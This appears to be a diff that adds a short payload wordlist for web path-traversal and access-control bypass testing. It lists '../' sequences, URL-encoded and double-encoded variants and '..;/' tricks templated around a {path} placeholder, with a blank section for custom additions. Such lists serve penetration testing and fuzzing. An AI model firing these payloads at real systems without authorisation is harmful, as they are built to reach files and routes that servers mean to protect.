@@ -1,0 +1,25 @@
+﻿===========================================================
+CORE PAYLOADS
+===========================================================
+/public/../{path}
+/static/../{path}
+/assets/../{path}
+/x/../{path}
+/safe/../{path}
+/%2e%2e/{path}
+/%252e%252e/{path}
+/{path}/../{path}
+/{path}/../../{path}
+/..;/{path}
+/%2e%2e%2f{path}
+/%252e%252e%252f{path}
+/%2e%2e/{path}/
+/./../{path}
+/foo/bar/../../{path}
+
+===========================================================
+CUSTOM APPEND SECTION - HIMANSHU
+===========================================================
+# Add your own payloads below
+# Keep same format
+# One payload per line
